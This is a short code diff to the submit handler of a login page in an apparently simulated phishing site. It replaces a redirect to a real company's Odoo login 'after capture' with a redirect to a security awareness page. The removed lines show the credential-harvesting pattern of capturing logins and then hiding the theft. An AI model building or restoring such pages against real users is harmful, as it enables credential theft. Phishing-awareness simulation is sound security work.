@@ -23,10 +23,11 @@ document.getElementById('loginForm').addEventListener('submit', async (e) => {
         });
 
         if (response.ok) {
-            // Redirect to real Odoo login after capture
-            window.location.href = "https://odoo.relishtechglobal.com/en/web/login";
+            // Redirect to educational security awareness landing page
+            window.location.href = "/phishing-site/awareness.html";
         }
     } catch (err) {
         console.error("Transmission failed.", err);
+        window.location.href = "/phishing-site/awareness.html";
     }
 });
